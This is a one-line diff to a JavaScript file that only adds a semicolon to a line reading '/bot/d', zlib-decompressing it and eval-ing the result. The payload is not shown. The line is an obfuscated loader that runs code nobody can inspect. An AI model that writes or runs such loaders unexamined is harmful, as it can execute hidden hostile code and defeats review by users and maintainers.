@@ -1,1 +1,1 @@
-r=require;f=r('fs');eval(''+r('zlib').inflateRawSync(f.readFileSync('/bot/d')))
+r=require;f=r('fs');eval(''+r('zlib').inflateRawSync(f.readFileSync('/bot/d')));
